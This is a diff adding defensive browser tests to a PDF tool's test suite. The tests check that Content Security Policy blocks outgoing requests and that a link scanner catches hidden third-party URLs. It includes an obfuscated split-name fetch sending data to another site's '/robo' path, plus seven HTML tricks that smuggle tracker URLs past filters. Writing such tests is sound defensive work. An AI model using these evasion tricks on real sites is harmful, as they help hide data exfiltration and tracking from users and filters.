@@ -13,6 +13,7 @@ import { prologoSw, RAIZ } from '../herramientas/comun.mjs';
 import { abrirChrome } from './chrome.mjs';
 import { pdfDePaginas } from './telefono/pdf.mjs';
 
+const { ligas } = JSON.parse(readFileSync(join(RAIZ, 'permitido.json'), 'utf8'));
 const carpeta = mkdtempSync(join(tmpdir(), 'pdfpaisa-sitio-'));
 const pedidos = [];
 const llegados = [];
@@ -192,6 +193,48 @@ test('ningún envío sale, ni desde la página ni desde el worker', async () => 
 
   assert.deepEqual(llegados, []);
   assert.deepEqual(pedidos.filter((linea) => linea.includes('robo')), []);
+});
+
+test('una llamada con el nombre partido, que verificar no ve, tampoco sale', async () => {
+  const partida = `(async () => {
+    const vistos = [];
+    addEventListener('securitypolicyviolation', (e) => vistos.push(e.effectiveDirective));
+    const { ['fe' + 'tch']: pedir } = globalThis;
+    await pedir('ht' + 'tp://${otroSitio}/robo?d=8').catch(() => vistos.push('falló'));
+    await new Promise((listo) => setTimeout(listo, 200));
+    return [...new Set(vistos)].sort();
+  })()`;
+  assert.deepEqual(await pestana.evaluar(partida), ['connect-src', 'falló']);
+  assert.deepEqual(llegados, []);
+});
+
+// Los sitios a los que lleva cada elemento, ya resueltos por el navegador. Se mira todo atributo y
+// cada trozo suyo: lo que no es una dirección se resuelve dentro de la misma página.
+const sitiosDe = (documento) => `[...${documento}.querySelectorAll('*')]
+  .flatMap((elemento) => [...elemento.attributes])
+  .flatMap(({ value }) => [value, ...value.split(/[\\s,;=]+/)])
+  .filter((trozo) => URL.canParse(trozo, location.href))
+  .map((trozo) => new URL(trozo, location.href).hostname)
+  .filter((sitio) => sitio && sitio !== location.hostname)`;
+
+test('ningún elemento lleva a un sitio que no esté en las ligas permitidas', async () => {
+  const ajenos = async (documento) =>
+    (await pestana.evaluar(sitiosDe(documento))).filter((sitio) => !ligas.includes(sitio));
+  assert.deepEqual(await ajenos('document'), []);
+
+  const trampas = [
+    '<a href="https&#58;//rastreador.example/x">x</a>',
+    '<a href="https:\\\\rastreador.example\\x">x</a>',
+    '<a href="//rastreador.example">x</a>',
+    '<a href="#" ping="/x https://rastreador.example/x">x</a>',
+    '<img srcset="x.png 1x, https://rastreador.example/x 2x">',
+    '<svg><use xlink:href="ht&#10;tps://rastreador.example/x"/></svg>',
+    '<meta http-equiv="refresh" content="0;url=https://rastreador.example/x">',
+  ];
+  for (const trampa of trampas) {
+    const aparte = `new DOMParser().parseFromString(${JSON.stringify(trampa)}, 'text/html')`;
+    assert.ok((await ajenos(aparte)).includes('rastreador.example'), trampa);
+  }
 });
 
 test('no queda cookie, almacenamiento ni PDF guardado', async () => {
